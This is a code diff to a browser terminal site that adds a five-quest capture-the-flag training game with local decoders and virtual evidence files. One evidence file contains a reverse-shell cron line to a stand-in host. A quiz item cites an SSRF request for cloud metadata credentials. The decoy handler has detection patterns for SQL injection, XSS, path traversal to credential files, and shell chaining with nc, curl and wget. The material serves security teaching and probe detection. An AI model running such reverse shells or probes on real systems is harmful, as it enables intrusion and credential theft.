@@ -1328,7 +1328,7 @@
       bottomDockGrid
     ]);
 
-    const LOCKED_QUICK_CMDS = ['challenge', 'hint', 'ctf-hud', 'help', 'status', 'clear'];
+    const LOCKED_QUICK_CMDS = ['quests', 'challenge', 'ls', 'tools', 'rank', 'ctf-hud', 'help'];
     const UNLOCKED_QUICK_CMDS = ['help', 'vdisplay', 'update', 'powershell', 'cmd', 'programs', 'files', 'ip', 'satellites', 'threats', 'settings', 'world', 'clear', 'logout'];
 
     const UNLOCKED_AUTOCOMPLETE = [
@@ -1734,7 +1734,7 @@
       });
     }
 
-    const VISITOR_QUICK_CMDS = ['vdisplay', 'cctv', 'anon', 'browser', 'leak', 'world', 'nav', 'whoami', 'logout'];
+    const VISITOR_QUICK_CMDS = ['quests', 'tools', 'rank', 'vdisplay', 'cctv', 'anon', 'browser', 'leak', 'world', 'nav', 'whoami', 'logout'];
 
     function renderQuickChips() {
       chipsWrap.textContent = '';
@@ -1831,14 +1831,14 @@
     function syncTerminalLockUi() {
       const role = getTerminalRole();
       if (role !== 'admin') {
-        promptPrefixEl.textContent = role === 'user' ? 'users@fs-os:~$' : 'fs-os@tty0:~$';
+        promptPrefixEl.textContent = role === 'user' ? 'mirage@fs-os:~$' : 'fs-os@tty0:~$';
         promptPrefixEl.classList.remove('is-root');
-        authBadgeEl.textContent = role === 'user' ? 'TTY0 // VISITOR (RESTRICTED)' : 'TTY0 // LOCKED';
+        authBadgeEl.textContent = role === 'user' ? 'TTY0 // SECTOR MIRAGE' : 'TTY0 // CTF LABYRINTH';
         authBadgeEl.className = role === 'user' ? 'cmd-auth-badge cmd-auth-badge--active' : 'cmd-auth-badge cmd-auth-badge--locked';
         diodeEl.className = role === 'user' ? 'hud-diode hud-diode--cyan' : 'hud-diode hud-diode--amber';
         inputEl.placeholder = role === 'user'
-          ? 'Visitor mode active — type "vdisplay", "cctv", "anon", "browser", "world", "nav", or "logout"...'
-          : 'TTY0 SEALED — type "challenge" to test your cybersecurity skills, or enter access directive...';
+          ? 'Sector Mirage active — type "quests", "tools", "vdisplay", "cctv", "anon", "browser", "world"...'
+          : 'TTY0 SEALED — type "quests", "challenge", "ls", or "tools" to begin CTF elevation...';
         shellModeBar.setAttribute('hidden', '');
         deckToggleBtn.setAttribute('hidden', '');
       } else {
@@ -3664,7 +3664,7 @@
           stage: 2,
           topic: 'Cloud Metadata Exploitation Triage',
           prompt: 'WAF Alert -> GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ — Name this 4-letter OWASP vulnerability class.',
-          hint: 'Forcing a backend server to fetch internal or cloud metadata URLs on the attacker\'s behalf (4-letter acronym).',
+          hint: 'Forcing a target server to fetch internal or cloud metadata URLs on the attacker\'s behalf (4-letter acronym).',
           answers: ['ssrf', 'server-side request forgery', 'server side request forgery']
         },
         {
@@ -3871,6 +3871,395 @@
       } catch (_e) { /* silent */ }
     }
 
+    // ==================== 5-QUEST PROGRESSIVE CTF CAMPAIGN & SANDBOXED EVIDENCE FILESYSTEM ====================
+    const CTF_RANKS = [
+      'RANK 0 // UNVERIFIED OBSERVER',
+      'RANK 1 // CIPHER ANALYST',
+      'RANK 2 // NETWORK HUNTER',
+      'RANK 3 // SECTOR MIRAGE OPERATIVE',
+      'RANK 4 // PHANTOM ARCHITECT',
+      'RANK 5 // LABYRINTH MASTER'
+    ];
+
+    const CTF_QUEST_CHAIN = [
+      {
+        id: 'OP-01',
+        rankNum: 1,
+        xp: 200,
+        title: 'Signal Intercept (Double-Layer Decoding)',
+        artifact: 'signal_01.hex',
+        objective: 'Inspect "signal_01.hex" using "cat signal_01.hex", unwrap Hex ("hex2txt") then Base64 ("b64dec"), and submit the captured flag with "flag <FS{...}>".',
+        hint: 'Run: cat signal_01.hex -> copy the hex into hex2txt <hex> -> pass the result into b64dec <b64>.',
+        answers: ['fs{signal_breach}', 'signal_breach']
+      },
+      {
+        id: 'OP-02',
+        rankNum: 2,
+        xp: 250,
+        title: 'Proxy Breach & Subnet Boundary Triage',
+        artifact: 'waf_alert.log',
+        objective: 'Read "waf_alert.log" with "cat waf_alert.log". Compute the exact IPv4 broadcast address of the targeted CIDR block using "cidr <ip/prefix>" and submit "verify <ip>".',
+        hint: 'Look for the /26 CIDR inside waf_alert.log and run: cidr 192.168.40.64/26',
+        answers: ['192.168.40.127', 'fs{192.168.40.127}']
+      },
+      {
+        id: 'OP-03',
+        rankNum: 3,
+        xp: 300,
+        title: 'Shadow Persistence Audit (Unlocks Sector Mirage!)',
+        artifact: 'crontab.bak',
+        objective: 'Examine "crontab.bak" via "cat crontab.bak". Identify the 4-digit SUID octal mode matching "-rwsr-xr-x" (test with "chmod 4755") and submit "verify <octal>" to unlock Sector Mirage.',
+        hint: 'Use "chmod 4755" in TTY0 to verify which 4-digit mode produces -rwsr-xr-x.',
+        answers: ['4755', 'fs{4755}']
+      },
+      {
+        id: 'OP-04',
+        rankNum: 4,
+        xp: 350,
+        title: 'Phantom JWT & XOR Keystream Extraction',
+        artifact: 'auth_jwt.tok',
+        objective: 'Inspect "auth_jwt.tok" with "cat auth_jwt.tok", decode its token payload using "jwtdec <token>", then decrypt the embedded xor_shard with "xor <key> <hex>" and submit "verify <key>".',
+        hint: 'Decode auth_jwt.tok with jwtdec, read xor_key & xor_shard, then run: xor 0x3F <xor_shard>',
+        answers: ['mirage_key', 'fs{mirage_key}']
+      },
+      {
+        id: 'OP-05',
+        rankNum: 5,
+        xp: 400,
+        title: 'Labyrinth Apex (4-Stage Chained Cipher Mastery)',
+        artifact: 'apex_shard.enc',
+        objective: 'Inspect "apex_shard.enc" ("cat apex_shard.enc"). Chain 3 tools in sequence: "b64dec" -> "rev" -> "atbash" to recover the 8-letter Apex Master Key, then submit "flag <key>" for Rank 5.',
+        hint: 'Step 1: b64dec TElWQUNWS1o=  | Step 2: rev <out>  | Step 3: atbash <out>',
+        answers: ['apexzero', 'fs{apexzero}', 'fs{apex_zero}']
+      }
+    ];
+
+    const CTF_SANDBOX_FILES = {
+      'briefing.txt': [
+        '==============================================================',
+        '  FS-OS // LABYRINTH CTF CAMPAIGN BRIEFING (SANDBOX SECTOR 00)',
+        '==============================================================',
+        'Welcome, Challenger. Every artifact in this sandbox belongs to',
+        'the 5-Quest Cybersecurity Progression Arena:',
+        '  OP-01 [signal_01.hex]   -> Rank 1: Cipher Analyst (+200 XP)',
+        '  OP-02 [waf_alert.log]   -> Rank 2: Network Hunter (+250 XP)',
+        '  OP-03 [crontab.bak]     -> Rank 3: Unlocks SECTOR MIRAGE (+300 XP)',
+        '  OP-04 [auth_jwt.tok]    -> Rank 4: Phantom Architect (+350 XP)',
+        '  OP-05 [apex_shard.enc]  -> Rank 5: Labyrinth Master (+400 XP)',
+        'Type "tools" to list 14 built-in decoders/calculators, "quests"',
+        'to check your active mission, or "challenge" for 18 bonus drills.'
+      ],
+      'signal_01.hex': [
+        '# [OP-01 INTERCEPTED TELEMETRY FRAME]',
+        '# Encoding Layers: HEX -> BASE64 -> FLAG',
+        'PAYLOAD_HEX = 52 6c 4e 37 55 30 6c 48 54 6b 46 4d 58 30 4a 53 52 55 46 44 53 48 30 3d',
+        '# Tip: hex2txt <hex>  then  b64dec <output>'
+      ],
+      'waf_alert.log': [
+        '2027-01-02T04:11:09Z [IDS-EDGE] ALERT vector=SSRF target=http://169.254.169.254/latest/meta-data/',
+        '2027-01-02T04:11:12Z [NET-SEG]  CONTAINED_SUBNET=192.168.40.64/26',
+        '2027-01-02T04:11:15Z [TASK]     OP-02 requires the exact broadcast IPv4 of CONTAINED_SUBNET.',
+        '# Tip: Run "cidr 192.168.40.64/26" right inside this terminal.'
+      ],
+      'crontab.bak': [
+        '# [OP-03 INCIDENT RESPONSE SNAPSHOT — SANDBOX]',
+        '-rwsr-xr-x 1 root shadow 48120 Jan 02 03:10 /opt/labyrinth/escalate_bin',
+        'MAGIC_HEADER = 7F 45 4C 46 02 01 01 00',
+        '*/5 * * * * shadow bash -i >& /dev/tcp/198.51.100.4/4444 0>&1',
+        '# [TASK] Submit the 4-digit SUID chmod octal for "-rwsr-xr-x" (test with "chmod 4755").'
+      ],
+      'auth_jwt.tok': [
+        '# [OP-04 PHANTOM SESSION TOKEN — RANK 4 ELEVATION]',
+        'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJvcCI6Ik9QLTA0Iiwibm9kZSI6InNlY3Rvci1taXJhZ2UiLCJ4b3Jfa2V5IjoiMHgzRiIsInhvcl9zaGFyZCI6IjcyIDc2IDZkIDdlIDc4IDdhIDYwIDc0IDdhIDY2IiwiaGludCI6InhvciAweDNGIDx4b3Jfc2hhcmQ-In0.sig_sealed',
+        '# Tip: Run "jwtdec <token>" then "xor 0x3F <xor_shard>".'
+      ],
+      'apex_shard.enc': [
+        '# [OP-05 LABYRINTH APEX FINAL SHARD — RANK 5 MASTERY]',
+        '# Cipher Chain: BASE64 -> REVERSE -> ATBASH',
+        'SHARD = TElWQUNWS1o=',
+        '# Tip: b64dec -> rev -> atbash -> submit with "flag <result>"'
+      ],
+      'dns_zone.txt': [
+        '; [PASSIVE DNS FORENSICS SAMPLE]',
+        'mirage.example.net.  300 IN TXT "v=spf1 ip4:203.0.113.42 ~all"',
+        '_dmarc.mirage.example.net. 300 IN TXT "v=DMARC1; p=reject; rua=mailto:sec@example.net"'
+      ],
+      'firewall.rules': [
+        '# [TOP-DOWN FIRST-MATCH RULE AUDIT SAMPLE]',
+        'RULE 01: ALLOW TCP DST 22 SRC ANY',
+        'RULE 02: DROP  TCP DST 22 SRC ANY  # Shadowed by Rule 01!'
+      ]
+    };
+
+    const CTF_STATE_KEY = 'fs_ctf_quest_state_v1';
+    function loadCtfQuestState() {
+      try {
+        const parsed = JSON.parse(global.sessionStorage.getItem(CTF_STATE_KEY) || '{}');
+        return {
+          solvedQuests: Array.isArray(parsed.solvedQuests) ? parsed.solvedQuests : [],
+          xp: Number(parsed.xp || 0) || 0,
+          rank: Math.max(0, Math.min(5, Number(parsed.rank || 0) || 0))
+        };
+      } catch (_e) {
+        return { solvedQuests: [], xp: 0, rank: 0 };
+      }
+    }
+    const ctfQuestState = loadCtfQuestState();
+    function saveCtfQuestState() {
+      try { global.sessionStorage.setItem(CTF_STATE_KEY, JSON.stringify(ctfQuestState)); } catch (_e) { /* ignore */ }
+    }
+    function getActiveQuest() {
+      return CTF_QUEST_CHAIN.find((q) => !ctfQuestState.solvedQuests.includes(q.id)) || CTF_QUEST_CHAIN[CTF_QUEST_CHAIN.length - 1];
+    }
+
+    function printQuestLadder() {
+      const active = getActiveQuest();
+      printLine('====================================================================', 'dim');
+      printLine(`[CTF CAMPAIGN] ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]} • ${ctfQuestState.xp} XP (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} CLEARED)`, 'ok');
+      CTF_QUEST_CHAIN.forEach((q) => {
+        const done = ctfQuestState.solvedQuests.includes(q.id);
+        const isCur = !done && active && active.id === q.id;
+        const badge = done ? '[CLEARED]' : (isCur ? '[ACTIVE ]' : '[LOCKED ]');
+        printLine(`  ${badge} ${q.id} — ${q.title} (${q.artifact} • +${q.xp} XP)`, done ? 'ok' : (isCur ? 'access' : 'dim'));
+      });
+      if (active && !ctfQuestState.solvedQuests.includes(active.id)) {
+        printLine(`MISSION : ${active.objective}`, 'sys');
+        printLine('SUBMIT  : flag <answer>  or  verify <answer>  •  Toolkit: "tools"  •  Files: "ls"', 'dim');
+      } else {
+        printLine('[APEX COMPLETE] You achieved RANK 5 // LABYRINTH MASTER! Keep sharpening skills via "challenge next".', 'ok');
+      }
+      printLine('====================================================================', 'dim');
+    }
+
+    function tryRunCtfToolkitCommand(cmd, restArgs, cleaned) {
+      if (cmd === 'quests' || cmd === 'quest' || cmd === 'missions') {
+        playHudSfx('tty-exec');
+        reportTerminalProbe(cleaned, 'CHALLENGE_VIEWED');
+        printQuestLadder();
+        return true;
+      }
+      if (cmd === 'rank' || cmd === 'score' || cmd === 'progress') {
+        playHudSfx('tty-exec');
+        printLine(`CLEARANCE : ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]}`, 'ok');
+        printLine(`SCORE XP  : ${ctfQuestState.xp} / 1500 XP  •  Quests Cleared: ${ctfQuestState.solvedQuests.length}/5`, 'sys');
+        printLine(`SEALS     : ${ctfQuestState.rank >= 3 ? 'SECTOR MIRAGE UNLOCKED' : `Solve OP-01..OP-03 (${3 - Math.min(3, ctfQuestState.rank)} remaining) to unlock Sector Mirage`}`, ctfQuestState.rank >= 3 ? 'ok' : 'warn');
+        return true;
+      }
+      if (cmd === 'tools' || cmd === 'toolkit') {
+        playHudSfx('tty-exec');
+        printLine('BUILT-IN SANDBOXED CTF ANALYSIS TOOLKIT (100% LOCAL IN-BROWSER):', 'ok');
+        printLine('  ls / cat <file> / grep <pat> <file> / strings <file> — Inspect sandbox CTF evidence', 'sys');
+        printLine('  b64dec <str>    | b64enc <str>         — Base64 decode & encode', 'sys');
+        printLine('  hex2txt <hex>   | txt2hex <str>        — Hexadecimal <-> ASCII converter', 'sys');
+        printLine('  xor <0xKEY> <hex-bytes>                — Single-byte XOR keystream decryptor', 'sys');
+        printLine('  rot13 <str>     | caesar <n> <str>     — ROT13 & custom Caesar shift', 'sys');
+        printLine('  atbash <str>    | rev <str>            — Atbash mirror (A<->Z) & string reverse', 'sys');
+        printLine('  bin2txt <bits>  | urldec <str>         — 8-bit Binary & URL percent decoder', 'sys');
+        printLine('  jwtdec <jwt>    | hash <text>          — JWT payload inspector & SHA-256 hash', 'sys');
+        printLine('  cidr <ip/mask>  | chmod <octal>        — IPv4 CIDR subnet & Linux SUID analyzer', 'sys');
+        printLine('  quests | challenge | flag <ans> | rank — Elevate clearance rank through 5 CTF quests', 'ok');
+        return true;
+      }
+      if (cmd === 'ls' || cmd === 'dir' || cmd === 'll') {
+        playHudSfx('tty-exec');
+        reportTerminalProbe(cleaned, 'CTF_SANDBOX_RECON');
+        printLine('SANDBOX ARTIFACTS (/labyrinth/evidence — Virtual CTF Quest Files):', 'ok');
+        Object.keys(CTF_SANDBOX_FILES).forEach((fn) => {
+          const lockedTag = (fn === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (fn === 'apex_shard.enc' && ctfQuestState.rank < 3)
+            ? '  [ELEVATE RANK TO INSPECT]'
+            : '';
+          printLine(`  -r--r--r--  ctf  ${fn.padEnd(18)}${lockedTag}`, lockedTag ? 'warn' : 'sys');
+        });
+        printLine('Tip: Read any file with "cat <filename>", e.g. "cat briefing.txt" or "cat signal_01.hex".', 'dim');
+        return true;
+      }
+      if (cmd === 'cat' || cmd === 'inspect' || cmd === 'type' || cmd === 'strings') {
+        const fn = restArgs.replace(/^.*\//, '').trim().toLowerCase();
+        if (!fn) {
+          printLine('[USAGE] cat <filename> — run "ls" to list available CTF evidence files.', 'warn');
+          return true;
+        }
+        if (!CTF_SANDBOX_FILES[fn]) {
+          return false;
+        }
+        if ((fn === 'auth_jwt.tok' && ctfQuestState.rank < 2) || (fn === 'apex_shard.enc' && ctfQuestState.rank < 3)) {
+          playHudSfx('tty-deny');
+          printLine(`[SEALED ARTIFACT] "${fn}" requires higher CTF Rank (Current: Rank ${ctfQuestState.rank}). Clear earlier quests ("quests") to unlock!`, 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        reportTerminalProbe(cleaned, 'CTF_ARTIFACT_READ');
+        printLine(`--- [${fn}] ---`, 'ok');
+        CTF_SANDBOX_FILES[fn].forEach((l) => printLine(l, 'sys'));
+        return true;
+      }
+      if (cmd === 'grep') {
+        const m = restArgs.match(/^(\S+)\s+(\S+)$/);
+        if (!m) { printLine('[USAGE] grep <keyword> <filename>', 'warn'); return true; }
+        const pat = m[1].toLowerCase();
+        const fn = m[2].replace(/^.*\//, '').toLowerCase();
+        const lines = CTF_SANDBOX_FILES[fn];
+        if (!lines) { printLine(`[GREP] Virtual file "${fn}" not found. Run "ls".`, 'warn'); return true; }
+        const hits = lines.filter((l) => l.toLowerCase().includes(pat));
+        playHudSfx('tty-exec');
+        if (!hits.length) printLine(`[GREP] 0 matches for "${pat}" in ${fn}.`, 'dim');
+        else hits.forEach((h) => printLine(`${fn}: ${h}`, 'ok'));
+        return true;
+      }
+      if (cmd === 'b64dec' || cmd === 'base64d') {
+        if (!restArgs) { printLine('[USAGE] b64dec <base64-string>', 'warn'); return true; }
+        try {
+          const norm = restArgs.replace(/-/g, '+').replace(/_/g, '/').replace(/\s+/g, '');
+          const pad = norm.length % 4 ? norm + '='.repeat(4 - (norm.length % 4)) : norm;
+          printLine(`[B64DEC] ${global.atob(pad)}`, 'ok');
+        } catch (_e) { printLine('[B64DEC] Invalid Base64 input.', 'warn'); }
+        playHudSfx('tty-exec');
+        return true;
+      }
+      if (cmd === 'b64enc') {
+        if (!restArgs) { printLine('[USAGE] b64enc <text>', 'warn'); return true; }
+        try { printLine(`[B64ENC] ${global.btoa(restArgs)}`, 'ok'); } catch (_e) { printLine('[B64ENC] ASCII input required.', 'warn'); }
+        playHudSfx('tty-exec');
+        return true;
+      }
+      if (cmd === 'hex2txt' || cmd === 'unhex') {
+        const cleanHex = restArgs.replace(/0x/gi, '').replace(/[^0-9a-f]/gi, '');
+        if (cleanHex.length < 2 || cleanHex.length % 2 !== 0) {
+          printLine('[USAGE] hex2txt <hex bytes> (e.g. hex2txt 55 45 68 42)', 'warn'); return true;
+        }
+        let out = '';
+        for (let i = 0; i < cleanHex.length; i += 2) out += String.fromCharCode(parseInt(cleanHex.slice(i, i + 2), 16));
+        playHudSfx('tty-exec');
+        printLine(`[HEX2TXT] ${out}`, 'ok');
+        return true;
+      }
+      if (cmd === 'txt2hex') {
+        if (!restArgs) { printLine('[USAGE] txt2hex <text>', 'warn'); return true; }
+        const out = [...restArgs].map((c) => c.charCodeAt(0).toString(16).padStart(2, '0')).join(' ');
+        playHudSfx('tty-exec');
+        printLine(`[TXT2HEX] ${out}`, 'ok');
+        return true;
+      }
+      if (cmd === 'xor') {
+        const partsX = restArgs.trim().split(/\s+/);
+        if (partsX.length < 2) { printLine('[USAGE] xor <0xKEY> <hex bytes> (e.g. xor 0x2A 79 62 6b 6e 65 7d)', 'warn'); return true; }
+        const key = parseInt(partsX[0], 16);
+        if (!Number.isFinite(key)) { printLine('[XOR] Invalid hex key (example: 0x2A or 0x3F).', 'warn'); return true; }
+        const bytesHex = partsX.slice(1).join('').replace(/0x/gi, '').replace(/[^0-9a-f]/gi, '');
+        if (bytesHex.length < 2 || bytesHex.length % 2 !== 0) { printLine('[XOR] Supply valid hex bytes after key.', 'warn'); return true; }
+        let out = '';
+        for (let i = 0; i < bytesHex.length; i += 2) out += String.fromCharCode(parseInt(bytesHex.slice(i, i + 2), 16) ^ (key & 0xff));
+        playHudSfx('tty-exec');
+        printLine(`[XOR 0x${(key & 0xff).toString(16).toUpperCase()}] ${out}`, 'ok');
+        return true;
+      }
+      if (cmd === 'rot13' || cmd === 'caesar') {
+        let shift = 13;
+        let textIn = restArgs;
+        if (cmd === 'caesar') {
+          const m = restArgs.match(/^(-?\d+)\s+([\s\S]+)$/);
+          if (!m) { printLine('[USAGE] caesar <shift> <text> (e.g. caesar -7 ZLUPAULS)', 'warn'); return true; }
+          shift = Number(m[1]);
+          textIn = m[2];
+        }
+        if (!textIn) { printLine('[USAGE] rot13 <text>', 'warn'); return true; }
+        const normShift = ((shift % 26) + 26) % 26;
+        const out = textIn.replace(/[a-zA-Z]/g, (c) => {
+          const base = c <= 'Z' ? 65 : 97;
+          return String.fromCharCode(((c.charCodeAt(0) - base + normShift) % 26) + base);
+        });
+        playHudSfx('tty-exec');
+        printLine(`[${cmd.toUpperCase()} ${shift >= 0 ? `+${shift}` : shift}] ${out}`, 'ok');
+        return true;
+      }
+      if (cmd === 'atbash') {
+        if (!restArgs) { printLine('[USAGE] atbash <text>', 'warn'); return true; }
+        const out = restArgs.replace(/[a-zA-Z]/g, (c) => {
+          const base = c <= 'Z' ? 65 : 97;
+          return String.fromCharCode(base + (25 - (c.charCodeAt(0) - base)));
+        });
+        playHudSfx('tty-exec');
+        printLine(`[ATBASH] ${out}`, 'ok');
+        return true;
+      }
+      if (cmd === 'rev' || cmd === 'reverse') {
+        if (!restArgs) { printLine('[USAGE] rev <text>', 'warn'); return true; }
+        playHudSfx('tty-exec');
+        printLine(`[REV] ${[...restArgs].reverse().join('')}`, 'ok');
+        return true;
+      }
+      if (cmd === 'urldec') {
+        if (!restArgs) { printLine('[USAGE] urldec <%XX string>', 'warn'); return true; }
+        try { printLine(`[URLDEC] ${decodeURIComponent(restArgs)}`, 'ok'); } catch (_e) { printLine('[URLDEC] Malformed percent-encoding.', 'warn'); }
+        playHudSfx('tty-exec');
+        return true;
+      }
+      if (cmd === 'bin2txt') {
+        const octets = restArgs.trim().split(/\s+/).filter((b) => /^[01]{8}$/.test(b));
+        if (!octets.length) { printLine('[USAGE] bin2txt <8-bit binary octets> (e.g. bin2txt 01010110 01001111)', 'warn'); return true; }
+        playHudSfx('tty-exec');
+        printLine(`[BIN2TXT] ${octets.map((b) => String.fromCharCode(parseInt(b, 2))).join('')}`, 'ok');
+        return true;
+      }
+      if (cmd === 'jwtdec') {
+        const segs = restArgs.trim().split('.');
+        if (segs.length < 2) { printLine('[USAGE] jwtdec <header.payload.sig>', 'warn'); return true; }
+        const decSeg = (seg) => {
+          const b = seg.replace(/-/g, '+').replace(/_/g, '/');
+          const p = b.length % 4 ? b + '='.repeat(4 - (b.length % 4)) : b;
+          return global.atob(p);
+        };
+        try {
+          playHudSfx('tty-exec');
+          printLine(`[JWT HEADER ] ${decSeg(segs[0])}`, 'sys');
+          printLine(`[JWT PAYLOAD] ${decSeg(segs[1])}`, 'ok');
+        } catch (_e) { printLine('[JWTDEC] Invalid JWT Base64URL segment.', 'warn'); }
+        return true;
+      }
+      if (cmd === 'cidr') {
+        const m = restArgs.trim().match(/^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})\/(\d{1,2})$/);
+        if (!m) { printLine('[USAGE] cidr <ipv4/prefix> (e.g. cidr 192.168.40.64/26)', 'warn'); return true; }
+        const octs = [Number(m[1]), Number(m[2]), Number(m[3]), Number(m[4])];
+        const prefix = Number(m[5]);
+        if (octs.some((o) => o > 255) || prefix < 0 || prefix > 32) { printLine('[CIDR] Out-of-range IPv4 or prefix.', 'warn'); return true; }
+        const ipInt = (((octs[0] << 24) >>> 0) | (octs[1] << 16) | (octs[2] << 8) | octs[3]) >>> 0;
+        const maskInt = prefix === 0 ? 0 : ((0xffffffff << (32 - prefix)) >>> 0);
+        const netInt = (ipInt & maskInt) >>> 0;
+        const bcastInt = (netInt | (~maskInt >>> 0)) >>> 0;
+        const toIp = (n) => `${(n >>> 24) & 255}.${(n >>> 16) & 255}.${(n >>> 8) & 255}.${n & 255}`;
+        const total = Math.pow(2, 32 - prefix);
+        const usable = prefix >= 31 ? total : Math.max(0, total - 2);
+        playHudSfx('tty-exec');
+        printLine(`[CIDR ${restArgs.trim()}] Network: ${toIp(netInt)} | Broadcast: ${toIp(bcastInt)} | Mask: ${toIp(maskInt)} | Usable Hosts: ${usable}`, 'ok');
+        return true;
+      }
+      if (cmd === 'chmod') {
+        const rawOct = restArgs.trim();
+        if (!/^[0-7]{3,4}$/.test(rawOct)) { printLine('[USAGE] chmod <3-or-4-digit octal> (e.g. chmod 4755)', 'warn'); return true; }
+        const pad4 = rawOct.length === 3 ? `0${rawOct}` : rawOct;
+        const sp = Number(pad4[0]);
+        const tri = (d, sBit, sChar) => {
+          const r = (d & 4) ? 'r' : '-';
+          const w = (d & 2) ? 'w' : '-';
+          const x = (d & 1) ? 'x' : '-';
+          if (!sBit) return r + w + x;
+          return r + w + (x === 'x' ? sChar : sChar.toUpperCase());
+        };
+        const sym = `-${tri(Number(pad4[1]), sp & 4, 's')}${tri(Number(pad4[2]), sp & 2, 's')}${tri(Number(pad4[3]), sp & 1, 't')}`;
+        const flags = [sp & 4 ? 'SUID' : '', sp & 2 ? 'SGID' : '', sp & 1 ? 'STICKY' : ''].filter(Boolean).join(', ') || 'Standard';
+        playHudSfx('tty-exec');
+        printLine(`[CHMOD ${pad4}] Symbolic: ${sym}  |  Special Bits: ${flags}`, 'ok');
+        return true;
+      }
+      if (cmd === 'hash' || cmd === 'sha256') {
+        if (!restArgs) { printLine('[USAGE] hash <text>', 'warn'); return true; }
+        playHudSfx('tty-exec');
+        SEC.sha256Hex(restArgs).then((hex) => printLine(`[SHA-256] ${hex}`, 'ok'));
+        return true;
+      }
+      return false;
+    }
+
     function printActiveCtfChallenge() {
       const ch = getActiveCtfChallenge();
       const layerNames = ['CRYPTO & MULTI-ENCODING', 'NETWORK & WEB FORENSICS', 'KERNEL, BINARY & DFIR'];
@@ -3880,56 +4269,49 @@
       printLine(`[LABYRINTH CTF // ${bar} :: ${layerLabel}]`, 'ok');
       printLine(`MODULE : ${ch.id} — ${ch.topic}`, 'access');
       printLine(`TASK   : ${ch.prompt}`, 'sys');
-      printLine('SOLVE  : Type "verify <answer>" • 1 cryptic nudge per layer: "hint" • Swap task: "challenge next"', 'dim');
-      printLine('WARNING: Clear all 3 layers to lift the first veil — or wonder what hides inside Sectors 04-09.', 'warn');
+      printLine('TOOLS  : Built-in decoders available ("tools" | "quests" | "ls") • Submit: "verify <answer>" • 1 nudge: "hint"', 'dim');
+      printLine('WARNING: Clear all 3 layers (or Quests OP-01..OP-03) to unlock Sector Mirage — and keep climbing to Rank 5!', 'warn');
       printLine('====================================================================', 'dim');
       if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
     }
 
     function renderEnigmaticDecoyResponse(cleaned, cmd, low) {
-      // Tease hackers, pentesters & curious minds with cryptic sealed-labyrinth telemetry (ZERO real secrets exposed!)
+      // Tease hackers & curious minds purely in-world (ZERO backend, admin, or credential disclosure!)
       if (/('\s*(or|and)\s*['\d]|union\s+select|select\s+.+\s+from|drop\s+table|sleep\s*\(|information_schema|--\s*$|\bor\s+1\s*=\s*1\b)/i.test(cleaned)) {
-        printLine('[SQLi SIGNATURE CAPTURED // OWASP A03] Cute SQL tautology. Zero SQL engine exists behind TTY0.', 'warn');
-        printLine('[FS-LABYRINTH] Real operators read protocols instead of pasting payloads. Think deeper — type "challenge" to face Layer 1/3.', 'sys');
+        printLine('[SQLi SIGNATURE CAPTURED // OWASP A03] Bold query injection — but this labyrinth gate speaks ciphers, not tables.', 'warn');
+        printLine('[FS-LABYRINTH] Real operators analyze artifacts instead of pasting payloads. Type "quests" or "ls" to begin OP-01.', 'sys');
         return true;
       }
       if (/(<script\b|javascript:|onerror\s*=|onload\s*=|document\.cookie|alert\s*\(|eval\s*\(|<svg\b|<img\s+[^>]*src=|__proto__)/i.test(cleaned)) {
-        printLine('[XSS / DOM INJECTION NEUTRALIZED] Strict CSP + textContent-only sandbox laughed at that payload.', 'warn');
-        printLine('[FS-LABYRINTH] Your script vector has been fingerprinted. Try real critical thinking: type "challenge".', 'sys');
+        printLine('[XSS / SCRIPT PROBE DEFLECTED] Strict sandbox policy absorbed that script tag harmlessly.', 'warn');
+        printLine('[FS-LABYRINTH] Ready for a real analytical puzzle? Type "quests" or "challenge".', 'sys');
         return true;
       }
       if (/(\.\.[\\/]|\/etc\/passwd|\/etc\/shadow|\.env\b|\.git[\\/]|\.vault|id_rsa|win\.ini)/i.test(cleaned)) {
-        printLine('root:x:0:0:MIRAGE_SENTINEL:/sealed/labyrinth/sector-09:/bin/false', 'dim');
-        printLine('omega:x:999:999:ENCRYPTED_VAULT_REDIRECT:/dev/null:/sbin/nologin', 'dim');
-        printLine('[PATH TRAVERSAL FINGERPRINTED] Decoy shadow served. No real host files live inside TTY0 — what else is in your playbook?', 'warn');
+        printLine('mirage:x:0:0:LABYRINTH_SENTINEL:/sealed/sector-09:/bin/false', 'dim');
+        printLine('cipher:x:999:999:TRY_THE_REAL_QUESTS:/labyrinth/evidence:/sbin/nologin', 'dim');
+        printLine('[DECOY SHADOW SERVED] Clever traversal attempt — real clues live inside "ls" virtual CTF artifacts. Try "cat briefing.txt".', 'warn');
         return true;
       }
       if (/([;&|`]\s*(cat|ls|id|whoami|uname|bash|sh|nc|curl|wget|python|powershell|cmd)\b|\$\([^)]+\)|\/bin\/(ba)?sh|reverse\s*shell)/i.test(cleaned)) {
-        printLine('[RCE / SHELL CHAIN BLOCKED] Zero OS shell is bound to public TTY0. Command-injection signature archived.', 'warn');
-        printLine('[FS-LABYRINTH] You are probing a zero-trust mirage. Crack all 3 CTF layers ("challenge") to see what waits behind the first veil.', 'sys');
-        return true;
-      }
-      if (/^(ls|dir|ll|tree|find)\b/i.test(low)) {
-        printLine('drwx------  0x09  omega   .sector-09-inner-vault/   [SEALED :: LAYER-OMEGA REQUIRED]', 'sys');
-        printLine('-r--------  0x03  shadow  labyrinth_key_shard.enc   [AES-256-GCM // 3 LAYERS LOCKED]', 'dim');
-        printLine('lrwxrwxrwx  0x01  mirage  access_portal -> /sealed/sector-mirage [CHALLENGE GATE]', 'access');
-        printLine('[RECON LOGGED] Directory listing is a sealed mirage. Type "challenge" to test if you can survive Layer 1/3.', 'warn');
+        printLine('[SHELL CHAIN CONTAINED] Command chaining deflected inside the sealed CTF sandbox.', 'warn');
+        printLine('[FS-LABYRINTH] Prove your skills legally through the 5-Quest Campaign: type "quests" or "tools".', 'sys');
         return true;
       }
       if (/^(whoami|id|uname|hostname|pwd|ps|netstat|ss|env|printenv|set)\b/i.test(low)) {
-        printLine('NODE     : PH-MIRAGE-09 // FS-OS LABYRINTH KERNEL [SIGNAL SCRAMBLED]', 'sys');
